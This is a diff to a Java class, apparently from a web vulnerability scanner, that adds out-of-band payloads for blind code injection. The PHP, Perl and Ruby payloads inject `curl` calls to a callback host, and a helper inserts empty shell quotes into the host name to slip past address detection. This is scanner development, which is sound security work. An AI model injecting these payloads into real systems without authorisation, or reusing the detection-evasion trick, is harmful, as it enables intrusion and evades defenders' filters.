@@ -34,6 +34,28 @@ public final class BlindCodeInjectionSupport {
         }
     }
 
+    /** An out-of-band (OOB) confirmation payload. {H} is the callback host. */
+    public record OobPayload(String language, String template) {
+        public String render(String host) {
+            return template.replace("{H}", splitForShell(host));
+        }
+
+        /**
+         * Puts an empty shell string into each part of the host name. Only a shell removes it.
+         * An application that finds plain addresses in text thus does not get the complete host.
+         * Double quotes are safe in the single quotes of the PHP forms.
+         */
+        private static String splitForShell(String host) {
+            String[] labels = host.split("\\.", -1);
+            for (int i = 0; i < labels.length; i++) {
+                if (!labels[i].isEmpty()) {
+                    labels[i] = labels[i].charAt(0) + "\"\"" + labels[i].substring(1);
+                }
+            }
+            return String.join(".", labels);
+        }
+    }
+
     private static final List<Payload> PAYLOADS =
             List.of(
                     new Payload("php", "';system('sleep {S}');//"),
@@ -52,19 +74,40 @@ public final class BlindCodeInjectionSupport {
                             "java",
                             "${''.getClass().forName('java.lang.Thread').sleep({S}000)}"));
 
+    // Out-of-band (OOB) confirmation payloads. Java is skipped: a correct EL network-fetch
+    // payload is fragile and not worth the added complexity for this rule.
+    private static final List<OobPayload> OOB_PAYLOADS =
+            List.of(
+                    new OobPayload("php", "';system('curl -s http://{H}/');//"),
+                    new OobPayload("php", "\";system('curl -s http://{H}/');//"),
+                    new OobPayload("php", "system('curl -s http://{H}/')"),
+                    new OobPayload("perl", "|curl -s http://{H}/"),
+                    new OobPayload("ruby", "|curl -s http://{H}/"));
+
     private BlindCodeInjectionSupport() {}
 
     public static List<Payload> payloadsFor(String path) {
+        return filterByLanguage(PAYLOADS, path, Payload::language);
+    }
+
+    /** Out-of-band confirmation payloads for the languages matching the path. */
+    public static List<OobPayload> oobPayloadsFor(String path) {
+        return filterByLanguage(OOB_PAYLOADS, path, OobPayload::language);
+    }
+
+    /** Keeps only the payloads whose language matches the path extension. */
+    private static <T> List<T> filterByLanguage(
+            List<T> all, String path, java.util.function.Function<T, String> languageOf) {
         String ext = extension(path);
         List<String> langs = languagesForExtension(ext);
-        List<Payload> out = new ArrayList<>();
-        for (Payload payload : PAYLOADS) {
-            if (langs.isEmpty() || langs.contains(payload.language())) {
-                out.add(payload);
+        List<T> out = new ArrayList<>();
+        for (T item : all) {
+            if (langs.isEmpty() || langs.contains(languageOf.apply(item))) {
+                out.add(item);
             }
         }
         if (out.isEmpty()) {
-            out.addAll(PAYLOADS);
+            out.addAll(all);
         }
         return out;
     }
